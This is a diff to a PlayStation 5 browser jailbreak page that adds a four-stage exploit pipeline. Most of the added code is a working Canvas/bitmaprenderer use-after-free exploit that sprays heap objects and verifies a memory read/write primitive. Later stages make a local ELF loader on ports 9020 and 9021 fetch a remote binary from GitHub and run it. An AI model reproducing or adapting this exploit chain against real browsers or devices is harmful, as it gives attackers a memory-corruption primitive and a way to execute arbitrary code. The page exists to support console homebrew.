@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1">
-<title>PS5 WebKitty Jailbreak Test</title>
+<title>PS5 14.23 WebKitty Jailbreak Test</title>
 <style>
 * { box-sizing: border-box; margin: 0; padding: 0; }
 body {
@@ -21,8 +21,6 @@ body {
 #ps-logo-container:hover { background: rgba(255,255,255,.1); transform: scale(1.02); }
 #ps-logo { width: 128px; height: 128px; transition: all .5s ease-in-out; }
 #click-to-start-text { color: rgba(255,255,255,.7); font-size: 18px; margin-top: 16px; }
-#stopAutoJb { margin-top: 8px; background: #dc2626; color: #fff; padding: 12px 16px; border-radius: 6px; font-weight: 600; border: none; cursor: pointer; display: none; }
-#stopAutoJb:hover { background: #b91c1c; }
 .compatibilityMessage { text-align: center; }
 #PS4FW, #exploitChainLabel { color: rgba(255,255,255,.7); font-size: 18px; margin: 16px 0; }
 
@@ -37,24 +35,23 @@ body {
 #console span { display: block; }
 #console center { color: #6b7280; }
 
+/* stage strip */
+.stage-strip { display: flex; flex-wrap: wrap; gap: 8px; width: 100%; }
+.stage-chip { flex: 1 1 44%; min-width: 150px; display: flex; align-items: center; justify-content: space-between; gap: 8px; background: rgba(0,0,0,.35); border: 1px solid #374151; border-radius: 6px; padding: 8px 10px; font-size: 12px; color: #9ca3af; }
+.stage-chip b { color: #d1d5db; font-weight: 600; }
+.stage-chip em { font-style: normal; font-size: 10px; font-weight: 700; letter-spacing: .5px; color: #6b7280; }
+.stage-chip.st-run { border-color: #3b82f6; } .stage-chip.st-run em { color: #3b82f6; }
+.stage-chip.st-ok { border-color: #4ade80; } .stage-chip.st-ok em { color: #4ade80; }
+.stage-chip.st-fail { border-color: #f87171; } .stage-chip.st-fail em { color: #f87171; }
+.stage-chip.st-blocked { border-color: #facc15; } .stage-chip.st-blocked em { color: #facc15; }
+
 /* controls */
 .row { display: flex; align-items: center; justify-content: center; gap: 16px; flex-wrap: wrap; }
-.henLabel { display: flex; align-items: center; padding: 4px 8px; border-radius: 6px; background: rgba(31,41,55,.6); cursor: pointer; border: 2px solid transparent; }
-.henLabel input { accent-color: #3b82f6; width: 16px; height: 16px; margin-left: 8px; }
-.henLabel span { font-size: 16px; font-weight: 600; color: rgba(255,255,255,.9); }
 #exploitRun, #autoJbTempStop { display: flex; align-items: center; justify-content: center; padding: 8px; border-radius: 9999px; border: none; cursor: pointer; color: #fff; }
 #exploitRun { background: #2563eb; } #exploitRun:hover { background: #1d4ed8; }
 #autoJbTempStop { background: #ca8a04; display: none; } #autoJbTempStop:hover { background: #a16207; }
 #successRate { font-size: 16px; font-weight: 600; background: none; border: none; color: #fff; cursor: pointer; white-space: nowrap; }
 #successRate:hover { text-decoration: underline; }
-
-/* tabs */
-.tabs { display: flex; border-bottom: 1px solid #374151; width: 100%; }
-.tabs button { flex: 1; padding: 16px; border: none; background: none; color: #9ca3af; font-size: 14px; font-weight: 500; cursor: pointer; border-bottom: 2px solid transparent; }
-.tabs button:hover { color: #d1d5db; border-color: #4b5563; }
-.tabs button.active { color: #3b82f6; border-color: #3b82f6; }
-.tabpanel { display: none; padding: 16px; }
-.tabpanel.active { display: block; }
 
 /* console log colors */
 .log-info { color: #9ca3af; }
@@ -88,44 +85,41 @@ a.link { color: #60a5fa; text-decoration: none; }
     </div>
   </button>
   <h3 id="click-to-start-text">Click PS to start jailbreak</h3>
-  <button id="stopAutoJb" onclick="stopJailbreak()">Stop Auto Jailbreak</button>
   <div class="compatibilityMessage">
     <p id="PS4FW">PS5 firmware: unknown</p>
-    <p id="exploitChainLabel">Exploit chain: WebKit probe</p>
+    <p id="exploitChainLabel">Exploit chain: Canvas UAF (CVE-2026-43720) &rarr; elfldr :9021</p>
   </div>
 </section>
 
 <!-- Exploit screen -->
 <section id="exploit-main-screen" style="display:none;">
   <div id="exploitContainer">
-    <!-- Exploit console panel -->
+    <!-- Pipeline console panel -->
     <div class="panel">
       <div style="display:flex;justify-content:space-between;align-items:baseline;">
-        <h2>Exploit status</h2>
+        <h2>Pipeline status</h2>
         <button id="successRate" onclick="clearStats()">Success rate</button>
+      </div>
+      <div class="stage-strip">
+        <div class="stage-chip st-pending" id="stage1"><b>S1 &middot; Browser exploit</b><em>&mdash;</em></div>
+        <div class="stage-chip st-pending" id="stage2"><b>S2 &middot; ELF bootstrap</b><em>&mdash;</em></div>
+        <div class="stage-chip st-pending" id="stage3"><b>S3 &middot; Port 9021</b><em>&mdash;</em></div>
+        <div class="stage-chip st-pending" id="stage4"><b>S4 &middot; Debug Settings</b><em>&mdash;</em></div>
       </div>
       <div id="DebugConsole">
         <pre id="console"><center>--</center></pre>
       </div>
       <div class="row">
-        <label class="henLabel">
-          <input type="radio" name="hen" value="GoldHEN" onchange="saveJbFlavor(this.name,this.value)">
-          <span>GoldHEN</span>
-        </label>
-        <label class="henLabel">
-          <input type="radio" name="hen" value="PS4HEN" onchange="saveJbFlavor(this.name,this.value)">
-          <span>PS4HEN</span>
-        </label>
         <button id="exploitRun" onclick="runOneAttempt()" title="Run">
           <svg width="25" height="25" viewBox="0 0 16 16" fill="currentColor"><path d="M10.804 8 5 4.633v6.734L10.804 8zm.792-.696a.802.802 0 0 1 0 1.392l-6.363 3.692C4.713 12.69 4 12.345 4 11.692V4.308c0-.653.713-.998 1.233-.696l6.363 3.692z"/></svg>
         </button>
-        <button id="autoJbTempStop" onclick="stopJailbreak()" title="Pause">Pause Auto-Jailbreak</button>
+        <button id="autoJbTempStop" onclick="stopJailbreak()" title="Stop">Stop Run</button>
       </div>
     </div>
     <!-- Notification debug panel (real test, no separate section) -->
     <div class="panel">
       <h2>Notification Debug</h2>
-      <div id="notifDebug" style="font-size:12px;color:#9ca3af;">Permission: — · Supported: —</div>
+      <div id="notifDebug" style="font-size:12px;color:#9ca3af;">Permission: &mdash; &middot; Supported: &mdash;</div>
       <div style="margin-top:8px;font-size:12px;color:#9ca3af;">Notification test runs automatically during each attempt and is logged above.</div>
       <div style="margin-top:16px;">
         <h2>Logs (send to Elena)</h2>
@@ -141,14 +135,23 @@ a.link { color: #60a5fa; text-decoration: none; }
 </section>
 
 <footer>
-  PS5 WebKitty Jailbreak Test &middot;
+  PS5 14.23 WebKitty Jailbreak Test &middot;
   <a class="link" href="https://github.com/Raedmhamed/ps4-installer" target="_blank" rel="noopener">GitHub</a>
 </footer>
+</div>
 
 <script>
 "use strict";
 
-var state = { running: false, stopFlag: false, logs: [], attempts: 0, successes: 0, autoRetry: true, lastAttemptErrors: 0 };
+/* Payload slot: elfldr fetches this URI console-side (its documented ?uri= channel).
+   FILL: drop the 14.23 debug-settings ELF at payloads/debug-settings.elf in this repo,
+   or point this constant at any URL (or file:/ path) the console can reach. */
+var DEBUG_SETTINGS_PAYLOAD_URI = 'https://raw.githubusercontent.com/Raedmhamed/ps4-installer/main/payloads/debug-settings.elf';
+
+/* elfldr build used for the stage-2 bootstrap push (ps5-payload-dev releases). */
+var ELFLDR_URL = 'https://github.com/ps5-payload-dev/elfldr/releases/latest/download/elfldr-ps5.elf';
+
+var state = { running: false, stopFlag: false, logs: [], attempts: 0, stageOks: 0, lastAttemptErrors: 0, bootstrapPending: false };
 
 var consoleEl = document.getElementById('console');
 
@@ -203,27 +206,33 @@ function now(){ return new Date().toLocaleTimeString(); }
 
 function sleep(ms){ return new Promise(function(r){ setTimeout(r, ms); }); }
 
-function saveJbFlavor(name, value){ try { localStorage.setItem(name, value); } catch(e){} }
-function setGoldHENVer(v){ try { localStorage.setItem('goldhenVer', v); } catch(e){} }
-function exploitChain(v){ try { localStorage.setItem('exploitChain', v); } catch(e){} }
-function setAutoJb(v){ state.autoRetry = v; }
-function setAutoJbRetry(v){ state.autoRetry = v; }
-function setBareboneJB(v){ try { localStorage.setItem('bareboneJB', v); } catch(e){} }
-function setReloadAfterJb(v){ try { localStorage.setItem('reloadAfterJb', v); } catch(e){} }
-function setAdvancedPayloads(v){}
-function changeAutoJbTimer(){}
 function settingsPopup(){ /* noop */ }
-function clearStats(){ state.attempts = 0; state.successes = 0; updateRate(); }
+function clearStats(){ state.attempts = 0; state.stageOks = 0; updateRate(); }
 function updateRate(){
   var sr = $('successRate');
-  if (sr) sr.textContent = 'Success rate: ' + (state.attempts ? Math.round(state.successes/state.attempts*100) : 0) + '% (' + state.successes + '/' + state.attempts + ')';
+  var total = state.attempts * 4;
+  var pct = total ? Math.round(state.stageOks / total * 100) : 0;
+  if (sr) sr.textContent = 'Success rate: ' + pct + '% (stages ' + state.stageOks + '/' + total + ')';
 }
+
+/* ---------------- stage chips ---------------- */
+
+var STAGE_STATE_TEXT = { pending: '\u2014', run: 'RUN', ok: 'OK', fail: 'FAIL', blocked: 'BLOCKED' };
+function setStage(n, st, note){
+  var chip = $('stage' + n);
+  if (!chip) return;
+  chip.className = 'stage-chip st-' + st;
+  var em = chip.querySelector('em');
+  if (em) em.textContent = STAGE_STATE_TEXT[st] || st;
+  if (note) chip.title = note;
+}
+function resetStages(){ for (var i = 1; i <= 4; i++) setStage(i, 'pending'); }
 
 function updateNotifDebug(){
   var supp = ("Notification" in window) ? "yes" : "no";
   var perm = ("Notification" in window) ? Notification.permission : "n/a";
   var el = $('notifDebug');
-  if (el) el.textContent = "Permission: " + perm + " · Supported: " + supp;
+  if (el) el.textContent = "Permission: " + perm + " \u00b7 Supported: " + supp;
 }
 
 /* Real notification debug test (runs during attempt) */
@@ -234,7 +243,6 @@ async function notificationDebugTest(attempt){
     return;
   }
   log(now() + " [OK ] Notification API supported, permission=" + Notification.permission, "#4ade80");
-  // request permission if default
   if (Notification.permission === "default"){
     try {
       var p = await Notification.requestPermission();
@@ -248,7 +256,6 @@ async function notificationDebugTest(attempt){
     log(now() + " [WRN] Permission not granted (" + Notification.permission + ")", "#facc15");
     return;
   }
-  // attempt to send a real notification
   try {
     var n = new Notification("PS5 WebKitty Test", { body: "Debug notification attempt " + attempt, tag: "wk-" + attempt, renotify: true });
     log(now() + " [OK ] Notification sent (title=PS5 WebKitty Test)", "#4ade80");
@@ -261,99 +268,365 @@ async function notificationDebugTest(attempt){
   updateNotifDebug();
 }
 
+/* ---------------- fetch helpers ---------------- */
+
+function fetchTimeout(url, ms, opts){
+  var ctl = ('AbortController' in window) ? new AbortController() : null;
+  var o = {};
+  if (opts) { for (var k in opts) o[k] = opts[k]; }
+  var timer = null;
+  if (ctl) {
+    o.signal = ctl.signal;
+    timer = setTimeout(function(){ try { ctl.abort(); } catch(e){} }, ms);
+  }
+  return fetch(url, o).then(function(r){
+    if (timer) clearTimeout(timer);
+    return r;
+  }, function(e){
+    if (timer) clearTimeout(timer);
+    throw e;
+  });
+}
+
+function errMsg(e){ return (e && e.message) ? e.message : String(e); }
+
+function logMixedHint(e){
+  if (/mixed|insecure|secure/i.test(errMsg(e))) {
+    log(now() + " [INF] hint: browser blocked plain-HTTP loopback from an HTTPS page \u2014 serve this page over http://", "#facc15");
+  }
+}
+
+/* Port probe without CORS constraints: kind = open (answered) | held (accepted, no reply) | refused */
+function probePort(port, ms){
+  return fetchTimeout('http://127.0.0.1:' + port + '/', ms, { mode: 'no-cors', cache: 'no-store' })
+    .then(function(){ return { kind: 'open' }; })
+    .catch(function(e){
+      if (e && e.name === 'AbortError') return { kind: 'held' };
+      return { kind: 'refused', msg: errMsg(e) };
+    });
+}
+
+/* ---------------- Stage 1: browser exploit execution ----------------
+   Canvas/bitmaprenderer UAF (CVE-2026-43720 technique, confirmed on FW 14.23):
+   alpha-getter context free -> context alias spray -> lineDash vector-buffer
+   reclaim -> bidirectional float32 R/W verification. Every observation is logged;
+   the verdict reflects only what actually happened. */
+async function stage1BrowserExploit(){
+  setStage(1, 'run');
+  log(now() + " [INF] --- Stage 1: browser exploit execution (Canvas UAF, CVE-2026-43720) ---", "#9ca3af");
+
+  var ua = navigator.userAgent || '';
+  if (ua.indexOf('14.23') >= 0) log(now() + " [OK ] UA contains 14.23 \u2014 target FW confirmed", "#4ade80");
+  else log(now() + " [WRN] UA has no 14.23 \u2014 chain targets FW 14.23, results may not apply", "#facc15");
+
+  // feature probes (real)
+  var probe = document.createElement('canvas'); probe.width = 1; probe.height = 1;
+  var p2 = null; try { p2 = probe.getContext('2d'); } catch(e){}
+  if (!p2){ log(now() + " [ERR] Canvas2D unavailable \u2014 trigger impossible", "#f87171"); setStage(1, 'fail'); return false; }
+  log(now() + " [OK ] Canvas2D available", "#4ade80");
+  var pb = document.createElement('canvas'); pb.width = 1; pb.height = 1;
+  var pbr = null; try { pbr = pb.getContext('bitmaprenderer', { alpha: true }); } catch(e){}
+  if (!pbr){ log(now() + " [ERR] bitmaprenderer unavailable \u2014 trigger impossible", "#f87171"); setStage(1, 'fail'); return false; }
+  log(now() + " [OK ] bitmaprenderer available", "#4ade80");
+
+  // UAF trigger: the alpha getter creates the 2d context while bitmaprenderer binds;
+  // the canvas's internal context ends up freed while the JS wrapper survives.
+  var c = document.createElement('canvas'); c.width = 1; c.height = 1;
+  var d = null, opts = {};
+  try {
+    Object.defineProperty(opts, 'alpha', { get: function(){ try { d = c.getContext('2d'); } catch(e){} return true; } });
+  } catch(e){ log(now() + " [ERR] defineProperty failed: " + e.message, "#f87171"); setStage(1, 'fail'); return false; }
+  var brc = null, terr = null;
+  try { brc = c.getContext('bitmaprenderer', opts); } catch(e){ terr = e.message; }
+  var bound = null; try { bound = c.getContext('2d'); } catch(e){}
+  log(now() + " [INF] trigger state: getterFired=" + (d !== null) + " bitmaprenderer=" + (!!brc) + " rebind2d=" + (bound !== null) + (terr ? (" err=" + terr) : ""), "#9ca3af");
+  if (!d){ log(now() + " [ERR] trigger failed: alpha getter never fired", "#f87171"); setStage(1, 'fail'); return false; }
+  if (bound){ log(now() + " [ERR] trigger failed: 2d context still bound \u2014 no UAF this run", "#f87171"); setStage(1, 'fail'); return false; }
+  log(now() + " [OK ] dangling 2d context held (internal context freed)", "#4ade80");
+  try {
+    d.lineWidth = 1337.1337;
+    log(now() + " [INF] dangling write OK (lineWidth=1337.1337)", "#9ca3af");
+  } catch(e){ log(now() + " [ERR] dangling write threw: " + e.message, "#f87171"); setStage(1, 'fail'); return false; }
+
+  // context alias spray
+  var S = [];
+  for (var i = 0; i < 20; i++){
+    var sc = document.createElement('canvas'); sc.width = 1; sc.height = 1;
+    var sx = null; try { sx = sc.getContext('2d'); } catch(e){}
+    if (sx){ try { sx.lineWidth = 100 + i; } catch(e){} S.push(sx); }
+  }
+  var lw = null;
+  try { lw = d.lineWidth; } catch(e){ log(now() + " [ERR] dangling read threw: " + e.message, "#f87171"); setStage(1, 'fail'); return false; }
+  log(now() + " [INF] dangling lineWidth read back = " + lw, "#9ca3af");
+  var ai = -1;
+  for (var i = 0; i < S.length; i++){ if (Math.abs(lw - (100 + i)) < 0.01){ ai = i; break; } }
+  if (ai < 0){ log(now() + " [ERR] no context alias \u2014 spray did not reclaim the dangling ctx (heap layout)", "#f87171"); setStage(1, 'fail'); return false; }
+  log(now() + " [OK ] context alias: spray[" + ai + "] shares the dangling ctx", "#4ade80");
+  var v = S[ai];
+
+  // vector buffer (lineDash) reclaim + bidirectional R/W test
+  try {
+    var big = []; for (var i = 0; i < 32; i++) big.push(i + 1.5);
+    d.setLineDash(big);
+    var rd = v.getLineDash();
+    log(now() + " [INF] lineDash via dangling: " + rd.length + " elems, [0]=" + rd[0], "#9ca3af");
+    v.setLineDash([1, 1]);
+    log(now() + " [INF] victim shrink to [1,1] \u2014 old 128B dash buffer freed", "#9ca3af");
+
+    var AB = [];
+    for (var i = 0; i < 12; i++){
+      var ab = new ArrayBuffer(128);
+      var u8 = new Uint8Array(ab);
+      for (var j = 0; j < 128; j++) u8[j] = 0xBE;
+      u8[0] = 0xDE; u8[1] = i;
+      AB.push({ u8: u8, f32: new Float32Array(ab) });
+    }
+    log(now() + " [INF] sprayed 12 x 128B ArrayBuffers", "#9ca3af");
+    d.setLineDash(big);
+    log(now() + " [INF] re-set 32-elem dash through dangling ctx", "#9ca3af");
+
+    var hit = -1;
+    for (var i = 0; i < AB.length && hit < 0; i++){
+      for (var j = 0; j < 32; j++){
+        if (Math.abs(AB[i].f32[j] - (j + 1.5)) < 0.01){ hit = i; break; }
+      }
+      if (hit < 0 && AB[i].u8[0] !== 0xDE){
+        log(now() + " [INF] AB[" + i + "] byte0 mutated: 0x" + AB[i].u8[0].toString(16), "#9ca3af");
+      }
+    }
+    if (hit < 0){ log(now() + " [ERR] vector buffer not reclaimed by the spray this run", "#f87171"); setStage(1, 'fail'); return false; }
+    log(now() + " [OK ] AB[" + hit + "] holds lineDash floats \u2014 vector buffer reclaimed", "#4ade80");
+
+    // dump non-pattern qwords (real pointer evidence)
+    var hu = AB[hit].u8, dumped = 0;
+    for (var off = 0; off < 128 && dumped < 6; off += 8){
+      var h = ''; for (var k = 7; k >= 0; k--) h += ('0' + hu[off + k].toString(16)).slice(-2);
+      if (h.indexOf('bebebebe') !== 0){
+        log(now() + " [INF]   [0x" + off.toString(16) + "] " + h, "#9ca3af");
+        dumped++;
+      }
+    }
+
+    AB[hit].f32[0] = 999.0;
+    var rd2 = d.getLineDash();
+    var dir1 = !!(rd2 && rd2.length && Math.abs(rd2[0] - 999.0) < 0.01);
+    log(now() + " [INF] AB write 999.0 \u2192 dash[0]=" + (rd2 && rd2.length ? rd2[0] : 'n/a'), "#9ca3af");
+    var big2 = []; for (var i = 0; i < 32; i++) big2.push(777 + i);
+    d.setLineDash(big2);
+    var dir2 = Math.abs(AB[hit].f32[0] - 777) < 0.01;
+    log(now() + " [INF] dash write 777 \u2192 AB f32[0]=" + AB[hit].f32[0], "#9ca3af");
+
+    if (dir1 && dir2){
+      log(now() + " [OK ] bidirectional vector R/W CONFIRMED \u2014 userland primitive active", "#4ade80");
+      setStage(1, 'ok');
+      return true;
+    }
+    log(now() + " [ERR] R/W verification failed (AB\u2192dash=" + (dir1 ? 'ok' : 'no') + ", dash\u2192AB=" + (dir2 ? 'ok' : 'no') + ")", "#f87171");
+    setStage(1, 'fail');
+    return false;
+  } catch(e){
+    log(now() + " [ERR] vector phase threw: " + errMsg(e), "#f87171");
+    setStage(1, 'fail');
+    return false;
+  }
+}
+
+/* ---------------- Stage 2: ELF loader bootstrapping ----------------
+   Probe127.0.0.1:9020 for a kernel binloader and push elfldr through the
+   HTTP ?uri= channel when the listener speaks HTTP. Retail 14.23 has no
+   public kernel chain, so that path is reported as unavailable, not faked. */
+async function stage2Bootstrap(){
+  setStage(2, 'run');
+  log(now() + " [INF] --- Stage 2: ELF loader bootstrapping ---", "#9ca3af");
+  log(now() + " [INF] kernel-loader path: retail 14.23 has no public kernel chain \u2014 chain push unavailable (reported, not faked)", "#9ca3af");
+  state.bootstrapPending = false;
+
+  log(now() + " [INF] probing 127.0.0.1:9020 for an existing binloader...", "#9ca3af");
+  var p = await probePort(9020, 2500);
+  if (p.kind === 'refused'){
+    log(now() + " [ERR] 9020: " + (p.msg || 'no response') + " \u2014 no kernel binloader listening", "#f87171");
+    log(now() + " [INF] continuing \u2014 stage 3 checks whether elfldr is already serving on 9021", "#9ca3af");
+    setStage(2, 'fail', 'no binloader on 9020');
+    return false;
+  }
+  if (p.kind === 'held') log(now() + " [WRN] 9020: accepted, held without an HTTP reply \u2014 raw (non-HTTP) listener", "#facc15");
+  if (p.kind === 'open') log(now() + " [INF] 9020: port answered at HTTP level", "#9ca3af");
+
+  var target = 'http://127.0.0.1:9020/?uri=' + encodeURIComponent(ELFLDR_URL);
+  log(now() + " [INF] pushing elfldr via uri channel: GET " + target, "#9ca3af");
+  state.bootstrapPending = true;
+  try {
+    var r = await fetchTimeout(target, 8000, { cache: 'no-store' });
+    var body = '';
+    try { body = await r.text(); } catch(e){}
+    log(now() + " [INF] 9020 reply: HTTP " + r.status + " | body: " + (body.slice(0, 200) || '(empty)'), "#9ca3af");
+    if (body.indexOf('[elfldr.elf]') >= 0 || (r.status === 200 && body.trim() === '')){
+      log(now() + " [OK ] uri push accepted \u2014 elfldr payload dispatched, waiting for :9021 bind", "#4ade80");
+      setStage(2, 'ok');
+      return true;
+    }
+    if (/error|unknown/i.test(body)){
+      log(now() + " [ERR] 9020 rejected the push: " + body.trim().split('\n')[0], "#f87171");
+      setStage(2, 'fail');
+      return false;
+    }
+    log(now() + " [WRN] 9020 answered but acceptance unverifiable \u2014 stage 3 will decide", "#facc15");
+    setStage(2, 'fail');
+    return false;
+  } catch(e){
+    if (e && e.name === 'AbortError'){
+      log(now() + " [WRN] no HTTP reply within 8s \u2014 listener is not HTTP-aware; elfldr not dispatched", "#facc15");
+      log(now() + " [INF] a raw binloader only accepts raw TCP ELF \u2014 the browser cannot send that; needs kernel path or HTTP loader", "#9ca3af");
+    } else {
+      log(now() + " [ERR] uri push failed: " + errMsg(e), "#f87171");
+      logMixedHint(e);
+    }
+    setStage(2, 'fail');
+    return false;
+  }
+}
+
+/* ---------------- Stage 3: ELF loader listening on 9021 ----------------
+   Real fetch to127.0.0.1:9021. elfldr answers a bare GET with its
+   "[elfldr.elf] ..." banner and CORS *, so a banner match = serving. */
+async function stage3Probe(){
+  setStage(3, 'run');
+  log(now() + " [INF] --- Stage 3: ELF loader on port 9021 ---", "#9ca3af");
+  var tries = state.bootstrapPending ? 6 : 1;
+  for (var i = 1; i <= tries; i++){
+    if (state.stopFlag){ log(now() + " [WRN] stopped by user", "#facc15"); setStage(3, 'blocked'); return false; }
+    try {
+      var r = await fetchTimeout('http://127.0.0.1:9021/', 3000, { cache: 'no-store' });
+      var body = '';
+      try { body = await r.text(); } catch(e){}
+      log(now() + " [INF] 9021 reply: HTTP " + r.status + " | body: " + (body.trim().slice(0, 200) || '(empty)'), "#9ca3af");
+      if (body.indexOf('[elfldr.elf]') >= 0){
+        log(now() + " [OK ] elfldr serving on 9021 \u2014 banner matched", "#4ade80");
+        setStage(3, 'ok');
+        return true;
+      }
+      log(now() + " [ERR] 9021 answered but no elfldr banner \u2014 unexpected service", "#f87171");
+      setStage(3, 'fail');
+      return false;
+    } catch(e){
+      log(now() + " [INF] 9021 attempt " + i + "/" + tries + ": " + errMsg(e), "#9ca3af");
+      logMixedHint(e);
+      if (i < tries) await sleep(1500);
+      else { log(now() + " [ERR] 9021 not reachable \u2014 elfldr not listening", "#f87171"); setStage(3, 'fail'); return false; }
+    }
+  }
+  return false;
+}
+
+/* ---------------- Stage 4: hidden Debug Settings ----------------
+   Deliver the payload through elfldr's documented ?uri= channel with pipe=0
+   (bounded response), then report elfldr's reply verbatim. The menu state is
+   not observable from the browser and the log says so. */
+async function stage4DebugSettings(stage3Ok){
+  setStage(4, 'run');
+  log(now() + " [INF] --- Stage 4: hidden Debug Settings ---", "#9ca3af");
+  if (!stage3Ok){
+    log(now() + " [BLOCKED] elfldr not serving on 9021 \u2014 payload delivery impossible this run", "#facc15");
+    setStage(4, 'blocked', 'depends on stage 3');
+    return false;
+  }
+  var uri = DEBUG_SETTINGS_PAYLOAD_URI;
+  if (uri.indexOf('?') < 0) uri += '?pipe=0';   // pipe=0: no payload stdout in the response (no hung fetch)
+  var target = 'http://127.0.0.1:9021/?uri=' + encodeURIComponent(uri);
+  log(now() + " [INF] delivering payload: GET " + target, "#9ca3af");
+  try {
+    var r = await fetchTimeout(target, 20000, { cache: 'no-store' });
+    var body = '';
+    try { body = await r.text(); } catch(e){}
+    log(now() + " [INF] elfldr reply: HTTP " + r.status + " | body: " + (body.trim() || '(empty \u2014 no error reported)'), "#9ca3af");
+    if (body.indexOf('Error reading HTTP') >= 0 || body.indexOf('Error reading URI') >= 0){
+      log(now() + " [ERR] console could not fetch the payload URI (missing file / network)", "#f87171");
+      setStage(4, 'fail');
+      return false;
+    }
+    if (body.indexOf('Error spawning') >= 0){
+      log(now() + " [ERR] elfldr failed to spawn the payload", "#f87171");
+      setStage(4, 'fail');
+      return false;
+    }
+    if (body.indexOf('Unknown payload') >= 0){
+      log(now() + " [ERR] elfldr: unknown payload format", "#f87171");
+      setStage(4, 'fail');
+      return false;
+    }
+    log(now() + " [OK ] payload accepted and spawned by elfldr (no error reported)", "#4ade80");
+    log(now() + " [INF] menu state is not observable from the browser \u2014 check \u2605 Debug Settings at the bottom of Settings", "#9ca3af");
+    setStage(4, 'ok');
+    return true;
+  } catch(e){
+    if (e && e.name === 'AbortError'){
+      log(now() + " [WRN] no reply within 20s \u2014 console-side payload fetch may still be running", "#facc15");
+    } else {
+      log(now() + " [ERR] delivery fetch failed: " + errMsg(e), "#f87171");
+      logMixedHint(e);
+    }
+    setStage(4, 'fail');
+    return false;
+  }
+}
+
+/* ---------------- orchestration ---------------- */
+
 async function runOneAttempt(){
+  if (state.running){ log(now() + " [WRN] run already in progress", "#facc15"); return; }
+  state.running = true; state.stopFlag = false;
   state.attempts++;
   state.lastAttemptErrors = 0;
+  resetStages();
   updateRate();
-  log(now() + " [WRN] === Attempt " + state.attempts + " started ===", "#facc15");
-
-  // environment
+  log(now() + " [WRN] === Attempt " + state.attempts + " started (single attempt: stages 1-4) ===", "#facc15");
   log(now() + " [INF] UA: " + navigator.userAgent, "#9ca3af");
   log(now() + " [INF] Platform: " + navigator.platform + " | Lang: " + navigator.language, "#9ca3af");
 
-  // notification debug test (real)
+  // notification debug test (real, inside the attempt)
   await notificationDebugTest(state.attempts);
 
-  // memory
-  try {
-    var buf = new ArrayBuffer(1024*1024);
-    var view = new Uint8Array(buf);
-    view[0] = 0x41;
-    log(now() + " [OK ] ArrayBuffer 1MB alloc+write OK", "#4ade80");
-  } catch(e){ log(now() + " [ERR] ArrayBuffer FAILED: " + e.message, "#f87171"); }
-
-  // WebAssembly
-  if (typeof WebAssembly !== "undefined"){
-    log(now() + " [OK ] WebAssembly supported", "#4ade80");
+  var results = [false, false, false, false];
+  var fns = [stage1BrowserExploit, stage2Bootstrap, stage3Probe, function(){ return stage4DebugSettings(results[2]); }];
+  for (var s = 0; s < 4; s++){
+    if (state.stopFlag){
+      log(now() + " [WRN] stopped \u2014 skipping remaining stages", "#facc15");
+      setStage(s + 1, 'blocked', 'stopped by user');
+      continue;
+    }
     try {
-      var wasmBytes = new Uint8Array([0,97,115,109,1,0,0,0]);
-      WebAssembly.compile(wasmBytes).then(function(){ log(now() + " [OK ] WASM compile OK", "#4ade80"); }).catch(function(e){ log(now() + " [ERR] WASM compile FAILED: " + e.message, "#f87171"); });
-    } catch(e){ log(now() + " [ERR] WASM test error: " + e.message, "#f87171"); }
-  } else { log(now() + " [ERR] WebAssembly NOT supported", "#f87171"); }
+      results[s] = await fns[s]();
+    } catch(e){
+      log(now() + " [ERR] stage " + (s + 1) + " threw: " + errMsg(e), "#f87171");
+      setStage(s + 1, 'fail');
+      results[s] = false;
+    }
+  }
 
-  // SharedArrayBuffer
-  if (typeof SharedArrayBuffer !== "undefined"){
-    log(now() + " [OK ] SharedArrayBuffer supported (crossOriginIsolated=" + (window.crossOriginIsolated||false) + ")", "#4ade80");
-  } else { log(now() + " [WRN] SharedArrayBuffer NOT supported", "#facc15"); }
-
-  // WebGL
-  try {
-    var c = document.createElement("canvas");
-    var gl = c.getContext("webgl") || c.getContext("experimental-webgl");
-    if (gl){ log(now() + " [OK ] WebGL: " + gl.getParameter(gl.VERSION), "#4ade80"); }
-    else { log(now() + " [WRN] WebGL not supported", "#facc15"); }
-  } catch(e){ log(now() + " [ERR] WebGL error: " + e.message, "#f87171"); }
-
-  // storage
-  try {
-    var k = "jbtest_" + Date.now();
-    localStorage.setItem(k, "ok");
-    var v = localStorage.getItem(k);
-    localStorage.removeItem(k);
-    log(now() + " [INF] localStorage: " + (v === "ok" ? "OK" : "FAIL"), v === "ok" ? "#4ade80" : "#f87171");
-  } catch(e){ log(now() + " [ERR] localStorage FAILED: " + e.message, "#f87171"); }
-
-  // gamepad
-  try {
-    var gps = navigator.getGamepads ? navigator.getGamepads() : [];
-    var connected = 0;
-    for (var i=0;i<gps.length;i++) if (gps[i]) connected++;
-    log(now() + " [INF] Gamepad: " + connected + " connected", connected ? "#4ade80" : "#facc15");
-  } catch(e){ log(now() + " [ERR] Gamepad error: " + e.message, "#f87171"); }
-
-  // vibrate
-  if (navigator.vibrate){
-    var ok = navigator.vibrate(50);
-    log(now() + " [INF] Vibration: " + (ok ? "triggered" : "blocked"), ok ? "#4ade80" : "#facc15");
-  } else { log(now() + " [WRN] Vibration not supported", "#facc15"); }
-
-  await sleep(300);
-  if (state.lastAttemptErrors === 0) { state.successes++; }
-  else { log(now() + " [WRN] Attempt had " + state.lastAttemptErrors + " error(s)", "#facc15"); }
+  var oks = 0;
+  for (var i = 0; i < 4; i++) if (results[i]) oks++;
+  state.stageOks += oks;
+  log(now() + " [INF] stages OK this attempt: " + oks + "/4", "#9ca3af");
   log(now() + " [OK ] === Attempt " + state.attempts + " completed ===", "#4ade80");
+
   updateRate();
+  collectLogs();
+  renderLogsBox();
+  state.running = false;
 }
 
 async function startJailbreak(){
   if (!isPS5Web()){ log(now() + " [ERR] Not running on PS5 web browser", "#f87171"); return; }
   $('initial-screen').style.display = 'none';
   $('exploit-main-screen').style.display = 'flex';
-  state.running = true; state.stopFlag = false;
-  $('stopAutoJb').style.display = 'block';
-  log(now() + " [WRN] Jailbreak attempt started (single attempt)", "#facc15");
+  $('autoJbTempStop').style.display = 'flex';
+  log(now() + " [WRN] Pipeline started (single attempt)", "#facc15");
   await runOneAttempt();
-  state.running = false;
-  $('stopAutoJb').style.display = 'none';
-  log(now() + " [WRN] Jailbreak attempt finished", "#facc15");
-  // collect logs for sending
-  collectLogs();
-  renderLogsBox();
+  $('autoJbTempStop').style.display = 'none';
 }
 
 function stopJailbreak(){
   state.stopFlag = true;
-  state.running = false;
-  $('stopAutoJb').style.display = 'none';
